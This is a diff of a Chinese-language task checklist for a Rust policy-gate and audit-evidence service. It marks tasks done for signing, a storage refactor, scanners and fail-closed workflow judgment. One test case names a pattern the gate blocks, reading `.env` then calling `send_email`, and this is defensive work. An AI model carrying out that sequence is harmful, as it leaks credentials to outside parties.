+- [x] **16.3 Ed25519 证据签名叠加在 `seal` 之上 + 密钥轮换**（P4）｜依赖：4.1、1.3｜来源：**必须新写**（`ed25519-dalek` 服务层/存证层）；签名对象为 seal 字节、叠加不替换（承接 **yucun** 可自验时间线思想）。`AuditRecord.signature=sign(priv,seal_bytes)`+`key_id`；`rotate` 生成新 `key_id` 旧公钥留验旧记录。验收：验签判定签发者真伪；篡改 seal 验签失败。
+- [x] **16.4 负金额/边界加固（`checked_mul` + 显式拒绝）**（P4）｜依赖：2.1｜来源：**Kani** 可证（承接 `decide_with_cap`）。`amount_cents` 解析用 `checked_mul` 防饱和掩盖溢出，上下限显式拒绝。验收：`i64::MAX`/负值边界不 panic、不误 allow。
 
 ---
 
@@ -280,7 +280,7 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done（EARS）**：可复现构建产物/容器镜像；部署脚本与文档齐备（依赖/配置/升级/回滚）；钉死 toolchain+lock+镜像 digest；P0 零退步。
 
-- [ ] **17.1 【移植】roselet/chime `rust-toolchain` + 多阶段 Dockerfile**（P5）｜依赖：2.3｜来源：**roselet** 工程化 / **chime** toolchain 锁。多阶段：`build`（固定 toolchain + `--locked`）→`runtime`（slim 仅二进制+静态 Web）。验收：`docker build` 可复现、产物附 SHA-256。
+- [x] **17.1 【移植】roselet/chime `rust-toolchain` + 多阶段 Dockerfile**（P5）｜依赖：2.3｜来源：**roselet** 工程化 / **chime** toolchain 锁。多阶段：`build`（固定 toolchain + `--locked`）→`runtime`（slim 仅二进制+静态 Web）。验收：`docker build` 可复现、产物附 SHA-256。
 - [ ] **17.2 `deploy/compose`（server+sqlite 卷+可选 postgres+nginx）**（P5）｜依赖：9.1、4.1｜来源：**必须新写**。验收：compose 一键起、SQLite 卷持久化。
 - [ ] **17.3 部署脚本 `init/start/upgrade/rollback` + `docs/DEPLOY.md`**（P5）｜依赖：17.2｜来源：**必须新写**。升级前自动备份、前向迁移、回滚退二进制+schema。验收：脚本按文档跑通升级/回滚。
 
@@ -292,7 +292,7 @@ P0（已完成基线，守护零退步）
 
 - [ ] **18.1 `/healthz` `/readyz` 探针 + 未就绪 fail-closed**（P5）｜依赖：9.1、4.1｜来源：**必须新写**。就绪=store 可达+active 策略已加载+proof 产物齐备；未就绪不进判定、被编排摘除。验收：store 不可达→readyz 失败且不服务。
 - [ ] **18.2 `tower` 限流 + 超时（429/504 fail-closed）**（P5）｜依赖：9.2｜来源：**必须新写**。按租户/凭据限额；超限 429、超时 504，均不返回 allow。验收：超限/超时用例无 allow 泄漏。
-- [ ] **18.3 `criterion` P99 基准 + `p99_report.json` 进 CI 门禁**（P5）｜依赖：9.1｜来源：**必须新写**。红线 native P99≤50ms、WASM≤100ms、≥100 QPS；超限判失败。验收：基准产出报告、CI 比较阈值零退步。
+- [x] **18.3 `criterion` P99 基准 + `p99_report.json` 进 CI 门禁**（P5）｜依赖：9.1｜来源：**必须新写**。红线 native P99≤50ms、WASM≤100ms、≥100 QPS；超限判失败。验收：基准产出报告、CI 比较阈值零退步。
 - [ ] **18.4 故障演练脚本 + 报告（无放行泄漏）**（P5）｜依赖：17.x、18.1–18.3｜来源：**google/anneal** 的 boundary-audit 方法论。注入 store 不可用/证明缺失/下游拒绝/限流/超时，断言无任何 allow 泄漏。验收：逐场景「零放行泄漏」报告可复核。
 
 ---
@@ -301,11 +301,11 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done**：证据收据绑定 source_hash 且源码变更即 stale；门禁负向覆盖双向对账；自研门禁能红不误报；供应链三项扫描阻断；P0 五门禁零退步。
 
-- [ ] **19.1 【移植】moonpub gates/evidence/gitleaks/pre-commit 全套**（P1）｜依赖：1.7｜来源：**moonpub**。接入 gates 清单/evidence 收据/gitleaks/pre-commit。验收：提交含疑似密钥被阻断。
+- [x] **19.1 【移植】moonpub gates/evidence/gitleaks/pre-commit 全套**（P1）｜依赖：1.7｜来源：**moonpub**。接入 gates 清单/evidence 收据/gitleaks/pre-commit。验收：提交含疑似密钥被阻断。
 - [ ] **19.2 证据收据扩展 `source_hash/test_count/coverage_floor/stale`**（P1）｜依赖：19.1｜来源：**moonpub**（对齐 `spec §8.6`）。证据单调性（新测试数不低于峰值，例外需理由）。验收：删测未声明理由→拒绝签发。
 - [ ] **19.3 门禁负向覆盖双向对账 `coverage.toml`**（P1）｜依赖：19.1｜来源：**moonpub**。每个门禁登记负向样本，清单↔检查链一一对应。验收：新增门禁未登记负向样本→对账失败。
 - [ ] **19.4 变异测试 + 零依赖属性测试**（P2）｜依赖：2.2、15.x｜来源：**moonpub** mutants。对 `merge_verdicts`/`parse` 关键分支变异，存活=失败；手写伪随机固定种子属性测试。验收：注入等价偏移→存活并判失败。
-- [ ] **19.5 `gitleaks`/`cargo-deny`/`typos` 三项扫描**（P1）｜依赖：19.1｜来源：**moonpub**。验收：植入假密钥/未登记 action/错拼→对应检查失败。
+- [x] **19.5 `gitleaks`/`cargo-deny`/`typos` 三项扫描**（P1）｜依赖：19.1｜来源：**moonpub**。验收：植入假密钥/未登记 action/错拼→对应检查失败。
 - [ ] **19.6 发布产物 `sha256` + release-smoke**（P2）｜依赖：17.1｜来源：**moonpub**（对齐 `spec §5.10`）。验收：篡改资产→smoke 失败。
 - [ ] **19.7 凭据/URL/错误去敏 + PII 掩码 + 媒体元数据剥离**（P1）｜依赖：15.1｜来源：**moonpub**（对齐 `spec §6.13`）。手写 Debug 掩码不泄露长度；媒体剥离 EXIF/GPS 残留阻断。验收：含 GPS 图片→剥离或阻断。
 
@@ -329,10 +329,10 @@ P0（已完成基线，守护零退步）
 > **阶段 Done（EARS）**：`cargo nextest` 全绿；`/decide`、`/audit`、`/policy`、`/policy/versions`、`/policy/rollback` 行为与重构前逐字节等价（含 4 个现有单测）；`just check-arch` 仍绿（core/evidence 依赖为空）；服务层不再出现「每 handler `AuditStore::open`」。
 
 - [ ] **21.1 定义 `Storage` 异步 trait + 领域类型**（P1 MVP·高）｜依赖：1.x｜来源：**接口契约照 design §2.12.1**；审计类型直接 **复用 `evidence::chain::AuditEntry`**；`PolicyRecord`/`WorkflowRunRow`/`StoreError` **必须新写**（无现成）。在 `crates/service/src/storage/mod.rs` 用 `#[async_trait]` 定义 `Storage: Send + Sync`，方法：审计 `append(tenant,action)->AuditEntry`、`head(tenant)->(u32,String)`（空链 `(0,GENESIS)`）、`all_by_tenant(tenant)`、`verify(tenant)`；策略 `save_policy(tenant,toml,proof_ref)->u32`、`current_policy(tenant)`、`policy_versions(tenant)`、`policy_toml(tenant,version)`；工作流 `put_workflow_run/get_workflow_run`（A0 可先占位，B0 填实）。依赖**仅加 `async-trait` 到 `crates/service`**（不进 core/evidence）。验收：trait 可对象化为 `Arc<dyn Storage>`；`cargo build -p factseal-service` 通过；core/evidence 的 `[dependencies]` 仍为空。
-- [ ] **21.2 【重构】现有 `store.rs`（`AuditStore`）→ `storage::sqlite::SqliteStore` 实现 `Storage`**（P1 MVP·高）｜依赖：21.1｜来源：**现有 `crates/service/src/store.rs` 直接改造**（8 个方法体已具备，只包 trait）；`Mutex<Connection>` 承接现有连接、`spawn_blocking` 桥接同步 rusqlite（design §2.12.1）。补齐 `head/verify` 的 **tenant 维度**（现状全局，改 `WHERE tenant=?`）；`init` 为 `policy` 表补 `tenant TEXT NOT NULL DEFAULT 'default'` 列（audit 已补）。验收：`SqliteStore` 全方法通过 trait 调用；同租户链 `verify` 通过、跨租户互不可见。
+- [x] **21.2 【重构】现有 `store.rs`（`AuditStore`）→ `storage::sqlite::SqliteStore` 实现 `Storage`**（P1 MVP·高）｜依赖：21.1｜来源：**现有 `crates/service/src/store.rs` 直接改造**（8 个方法体已具备，只包 trait）；`Mutex<Connection>` 承接现有连接、`spawn_blocking` 桥接同步 rusqlite（design §2.12.1）。补齐 `head/verify` 的 **tenant 维度**（现状全局，改 `WHERE tenant=?`）；`init` 为 `policy` 表补 `tenant TEXT NOT NULL DEFAULT 'default'` 列（audit 已补）。验收：`SqliteStore` 全方法通过 trait 调用；同租户链 `verify` 通过、跨租户互不可见。
 - [ ] **21.3 `storage::factory`：依 env 构造 `Arc<dyn Storage>` + 启动探测**（P1 MVP·高）｜依赖：21.2｜来源：**必须新写**（选择逻辑无现成；阈值常量照 design §2.12.3）。A0 仅 `sqlite` 分支（`FACTSEAL_STORAGE=sqlite` 或测试/离线默认），返回 `Arc<dyn Storage>` 供 `server` 注入。验收：`factory::build()` 返回 trait 对象；非法/缺失配置不 panic（A1 再升级为 PG fail-closed）。
-- [ ] **21.4 【重构】`server.rs` `AppState` 改注入 `Arc<dyn Storage>`，删除每 handler `open`**（P1 MVP·高）｜依赖：21.2、21.3｜来源：**现有 `crates/service/src/server.rs` 改造**（7 处 `AuditStore::open` → `st.storage.*`）；`AppState { storage: Arc<dyn Storage>, auth: Arc<Auth>, policy: Arc<Mutex<Policy>> }`（design §2.12.6）。`decide/audit/get_policy/put_policy/policy_versions/rollback` 全部经 trait 访问，写失败仍 fail-closed（现状 500）。验收：端点无 `AuditStore::open`；响应字段/状态码与重构前一致。
-- [ ] **21.5 A0 契约测试 + 零退步回归**（P1 MVP·高）｜依赖：21.4｜来源：**现有 `server.rs`/`store.rs` 的 4 个单测平移** + design §2.14.1「存储契约」行。覆盖：append/head/all_by_tenant/verify/save/current/versions/toml 全链路（SQLite）；`auth_member_allowed_nonmember_403`、`policy_versions_rollback_persist`、`audit_filters_by_tenant`、`policy_requires_proof_ref` 全绿；`just check-arch`、`cargo nextest` 全绿。验收：重构前后 4 个端点测试断言不变；`check-arch` 绿。
+- [x] **21.4 【重构】`server.rs` `AppState` 改注入 `Arc<dyn Storage>`，删除每 handler `open`**（P1 MVP·高）｜依赖：21.2、21.3｜来源：**现有 `crates/service/src/server.rs` 改造**（7 处 `AuditStore::open` → `st.storage.*`）；`AppState { storage: Arc<dyn Storage>, auth: Arc<Auth>, policy: Arc<Mutex<Policy>> }`（design §2.12.6）。`decide/audit/get_policy/put_policy/policy_versions/rollback` 全部经 trait 访问，写失败仍 fail-closed（现状 500）。验收：端点无 `AuditStore::open`；响应字段/状态码与重构前一致。
+- [x] **21.5 A0 契约测试 + 零退步回归**（P1 MVP·高）｜依赖：21.4｜来源：**现有 `server.rs`/`store.rs` 的 4 个单测平移** + design §2.14.1「存储契约」行。覆盖：append/head/all_by_tenant/verify/save/current/versions/toml 全链路（SQLite）；`auth_member_allowed_nonmember_403`、`policy_versions_rollback_persist`、`audit_filters_by_tenant`、`policy_requires_proof_ref` 全绿；`just check-arch`、`cargo nextest` 全绿。验收：重构前后 4 个端点测试断言不变；`check-arch` 绿。
 
 ---
 
@@ -342,14 +342,14 @@ P0（已完成基线，守护零退步）
 > **复用基线**：逐步判定 **复用 `core::gate::{decide_with_policy, OperationRequest, Decision}`**；跨步累积 **复用 `service::flow_session::SessionFlow`**（已实现 `observe(tool,detail)->FlowVerdict`）；链/封签 **复用 `evidence::{seal, chain::{AuditEntry, Anchor, GENESIS}}`** 与 A0 `Storage::append`；收据三栏方法论借鉴 **google/anneal receipt（仅方法论，不搬代码）**，收据文本需新写。
 > **阶段 Done（EARS）**：3 步「审批(allow)→退款(超限 block)→通知(未执行)」闭环出整体收据；中途 Block 整条拦并逐步留痕；`/decide` 与 `/workflow/check` 单步同操作**判定与封签逐字节一致**；幂等重放同结果不新增矛盾留痕；单测 + 端到端全绿、P0 零退步。
 
-- [ ] **22.1 `workflow.rs` 数据结构 `Workflow/Step/StepVerdict/WorkflowReceipt/OverallVerdict/RunState`**（P1 MVP·高）｜依赖：21.1、2.1｜来源：**结构照 design §2.13.2 / spec §8.9，必须新写外壳类型**；`OperationRequest`/`Decision`/`Channel` **复用 `core::gate`**，`Seal`/`Anchor` **复用 `evidence`**。`step_index` 从 1 递增；`overall_verdict={Allow,Block,PendingReview}`；`run_state={Pending,Running,Allowed,Blocked,PendingReview}`；`anchor={len,head_seal}`。验收：类型可编译，字段与 spec §8.9 对齐。
-- [ ] **22.2 顺序逐步判定 + 聚合（Block>Review>Allow）+ 中止语义**（P1 MVP·高）｜依赖：22.1｜来源：**复用 `core::gate::decide_with_policy`**（与 `/decide` 同函数、同策略版本）与「拦截优先」合并语义（现有内联/2.2 抽出）。校验定义（≥1 步、`step_index` 连续、tenant 由凭据推导）；严格按 `step_index` 升序逐条判；某步 Block ⇒ 终止、`overall=Block`、后续 `executed=false`；某步 Review ⇒ 终止、`overall=PendingReview`；全 Allow ⇒ `Allow`。**不自做编排/重排/重试**。验收：3 步样例第 2 步 Block→第 3 步未执行；全 Allow→Allow。
-- [ ] **22.3 每步写同租户审计链 + 跨步 `SessionFlow` 累积**（P1 MVP·高）｜依赖：22.2、21.4｜来源：**复用 A0 `Storage::append(tenant,action)`**（得 `seq/prev_seal/seal`，`entry_seal` 由 evidence 算）+ **现有 `service::flow_session::SessionFlow::observe`**；链语义全在 `evidence::chain`。每步 append 后 `prev_seal` 相接；每步 `flow.observe(tool,detail)` 累积（跨步「读 `.env`→`send_email`」可拦）。验收：同租户链 `verify` 通过、`StepVerdict.seal` 与单步 `/decide` 同算法。
-- [ ] **22.4 聚合封签 `workflow_seal` + 锚点 `anchor` + 三栏收据**（P1 MVP·高）｜依赖：22.3｜来源：**复用 `evidence::seal`**（对有序 `steps[].seal` + `overall_verdict` + `policy_version` 再封签，版本化 `SEAL_ALGO_V1`）+ **`evidence::chain::Anchor::of`/`head`**；三栏 `proven/assumed/not_covered` 方法论借 **anneal（仅方法论）**，文本必须新写（`not_covered` 必含「聚合封签可复核 ≠ 整条业务合法」）。验收：`workflow_seal` 可复算；`verify(tenant)` + `verify_against_anchor` 通过；篡改/删尾报断点。
+- [x] **22.1 `workflow.rs` 数据结构 `Workflow/Step/StepVerdict/WorkflowReceipt/OverallVerdict/RunState`**（P1 MVP·高）｜依赖：21.1、2.1｜来源：**结构照 design §2.13.2 / spec §8.9，必须新写外壳类型**；`OperationRequest`/`Decision`/`Channel` **复用 `core::gate`**，`Seal`/`Anchor` **复用 `evidence`**。`step_index` 从 1 递增；`overall_verdict={Allow,Block,PendingReview}`；`run_state={Pending,Running,Allowed,Blocked,PendingReview}`；`anchor={len,head_seal}`。验收：类型可编译，字段与 spec §8.9 对齐。
+- [x] **22.2 顺序逐步判定 + 聚合（Block>Review>Allow）+ 中止语义**（P1 MVP·高）｜依赖：22.1｜来源：**复用 `core::gate::decide_with_policy`**（与 `/decide` 同函数、同策略版本）与「拦截优先」合并语义（现有内联/2.2 抽出）。校验定义（≥1 步、`step_index` 连续、tenant 由凭据推导）；严格按 `step_index` 升序逐条判；某步 Block ⇒ 终止、`overall=Block`、后续 `executed=false`；某步 Review ⇒ 终止、`overall=PendingReview`；全 Allow ⇒ `Allow`。**不自做编排/重排/重试**。验收：3 步样例第 2 步 Block→第 3 步未执行；全 Allow→Allow。
+- [x] **22.3 每步写同租户审计链 + 跨步 `SessionFlow` 累积**（P1 MVP·高）｜依赖：22.2、21.4｜来源：**复用 A0 `Storage::append(tenant,action)`**（得 `seq/prev_seal/seal`，`entry_seal` 由 evidence 算）+ **现有 `service::flow_session::SessionFlow::observe`**；链语义全在 `evidence::chain`。每步 append 后 `prev_seal` 相接；每步 `flow.observe(tool,detail)` 累积（跨步「读 `.env`→`send_email`」可拦）。验收：同租户链 `verify` 通过、`StepVerdict.seal` 与单步 `/decide` 同算法。
+- [x] **22.4 聚合封签 `workflow_seal` + 锚点 `anchor` + 三栏收据**（P1 MVP·高）｜依赖：22.3｜来源：**复用 `evidence::seal`**（对有序 `steps[].seal` + `overall_verdict` + `policy_version` 再封签，版本化 `SEAL_ALGO_V1`）+ **`evidence::chain::Anchor::of`/`head`**；三栏 `proven/assumed/not_covered` 方法论借 **anneal（仅方法论）**，文本必须新写（`not_covered` 必含「聚合封签可复核 ≠ 整条业务合法」）。验收：`workflow_seal` 可复算；`verify(tenant)` + `verify_against_anchor` 通过；篡改/删尾报断点。
 - [ ] **22.5 `workflow_run` 持久化（SQLite）+ 幂等 `(tenant,run_id)`**（P1 MVP·高）｜依赖：22.4、21.2｜来源：**表结构照 design §2.12.4 `0002`，必须新写**；`Storage::put/get_workflow_run` 填实（21.1 占位）。主键 `(tenant, workflow_run_id)`；判定前 `get` 命中即返回首次 `receipt_json`、**不重复 append**；MVP 先写 `running` 占位→逐步骤更新终态。诚实标注崩溃窗口不覆盖（design §2.13.7）。验收：同 `run_id` 提交两次返回首次结论、审计链无重复矛盾记录。
 - [ ] **22.6 端点 `POST /workflow/check` + `GET /workflow/{run_id}`**（P1 MVP·高）｜依赖：22.5｜来源：**现有 `server.rs` handler+auth 风格改造**；路由与异常映射照 design §2.13.5，**必须新写**。`tenant` 由 header/凭据推导（`tenant_user` 现状），**不信任请求体**；鉴权复用 **`Auth::can`**（simple-zanzibar）。异常：401 未鉴权 / 403 跨租户 / 400 定义非法 / 503 存储不可用（fail-closed）/ GET 404。验收：合法 3 步返回整体收据 JSON；非法步骤 400；无凭据 401。
-- [ ] **22.7 B0 单测 + 端到端（闭环 / Block / Review / 跨步流 / 完整性 / 幂等 / 零退步）**（P1 MVP·高）｜依赖：22.6｜来源：**design §2.14.1「Workflow」各行 + §2.13.6**；零退步对账借 **chime golden 两段式**。用例：①3 步全 Allow→ALLOW 收据；②第 2 步超上限→BLOCK、第 3 步未执行；③某步命中 Review→PENDING_REVIEW；④`read .env`→`send_email` 跨步 Block；⑤篡改/删尾→锚点校验失败；⑥同 run 二次→同结论；⑦`/decide` 与 `/workflow` 单步同操作**判定+封签逐字节一致**。验收：7 类用例全绿。
-- [ ] **22.8 B0 fail-closed：策略不可用/判定异常/存证失败 → 不放行**（P1 MVP·高）｜依赖：22.6｜来源：design §2.13.3 fail-closed。策略未加载/判定异常→该步转 Review/Block、整条不放行；`Storage::append` 失败→该步及整条 fail-closed（不因存不了留痕就放行）；空工作流/跳号→拒绝不判定。验收：模拟存证失败不返回 allow。
+- [x] **22.7 B0 单测 + 端到端（闭环 / Block / Review / 跨步流 / 完整性 / 幂等 / 零退步）**（P1 MVP·高）｜依赖：22.6｜来源：**design §2.14.1「Workflow」各行 + §2.13.6**；零退步对账借 **chime golden 两段式**。用例：①3 步全 Allow→ALLOW 收据；②第 2 步超上限→BLOCK、第 3 步未执行；③某步命中 Review→PENDING_REVIEW；④`read .env`→`send_email` 跨步 Block；⑤篡改/删尾→锚点校验失败；⑥同 run 二次→同结论；⑦`/decide` 与 `/workflow` 单步同操作**判定+封签逐字节一致**。验收：7 类用例全绿。
+- [x] **22.8 B0 fail-closed：策略不可用/判定异常/存证失败 → 不放行**（P1 MVP·高）｜依赖：22.6｜来源：design §2.13.3 fail-closed。策略未加载/判定异常→该步转 Review/Block、整条不放行；`Storage::append` 失败→该步及整条 fail-closed（不因存不了留痕就放行）；空工作流/跳号→拒绝不判定。验收：模拟存证失败不返回 allow。
 
 ---
 
@@ -429,13 +429,13 @@ P0（已完成基线，守护零退步）
 
 ## 附录 C：架构决策新增任务
 
-- [ ] **P4-签名.1** 服务层 Ed25519 签名证据包（`ed25519` crate；复用 `core::receipt` 内容 + anneal receipt 精神）
-- [ ] **P4-锚定.1** 核心链锚定：`AuditEntry`/`receipt` 加 `chain_len`+`head_seal`；`verify(anchor)` 包含校验（复用现有 `evidence::chain`）
+- [x] **P4-签名.1** 服务层 Ed25519 签名证据包（`ed25519` crate；复用 `core::receipt` 内容 + anneal receipt 精神）
+- [x] **P4-锚定.1** 核心链锚定：`AuditEntry`/`receipt` 加 `chain_len`+`head_seal`；`verify(anchor)` 包含校验（复用现有 `evidence::chain`）
 - [ ] **P4-完整性.1** 构建脚本注入 wasm sha256 → `web/integrity.json` + 前端加载前 fail-closed 比对（复用 roselet wasm 加载封装）
-- [ ] **P2-服务端.1** 服务端权威判定 API（axum，服务层），客户端不承载权威（对应 design 附录 Z-4）
+- [x] **P2-服务端.1** 服务端权威判定 API（axum，服务层），客户端不承载权威（对应 design 附录 Z-4）
 
 ## 附录 D：来源补充任务（simple-zanzibar / qintopia-agent-os）
 
-- [ ] **P1-3.x（鉴权）**：引入 `simple-zanzibar = "0.2.1"`（服务层），封装 `ZanzibarEngine`——租户/角色/资源 check/lookup/expand；schema DSL 定义 factseal 的 tenant/role/resource/relation。
+- [x] **P1-3.x（鉴权）**：引入 `simple-zanzibar = "0.2.1"`（服务层），封装 `ZanzibarEngine`——租户/角色/资源 check/lookup/expand；schema DSL 定义 factseal 的 tenant/role/resource/relation。
 - [ ] **P2/P4（治理）**：参考 `qintopia-agent-os` 的 registry(yaml)、agent allowed/forbidden、workflow、deploy smoke/rollback 结构（借结构，不搬 TS）。
 - [ ] （可选）接 `release-please` 自动 changelog（借鉴 qintopia）。
